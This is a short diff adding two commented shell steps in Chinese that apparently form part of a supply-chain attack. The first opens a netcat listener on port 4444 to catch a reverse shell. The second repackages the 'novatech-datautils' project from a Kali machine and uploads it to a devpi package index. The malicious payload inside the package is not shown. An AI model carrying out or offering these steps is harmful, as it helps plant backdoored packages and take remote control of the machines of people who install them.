@@ -1,0 +1,5 @@
+# 步驟1：確認 nc listener 在另一個 terminal 已開啟
+nc -lvnp 4444
+
+# 步驟2：重新打包並上傳（在 novatech-datautils 目錄下執行）
+cd /home/kali/novatech-datautils && python -m devpi upload
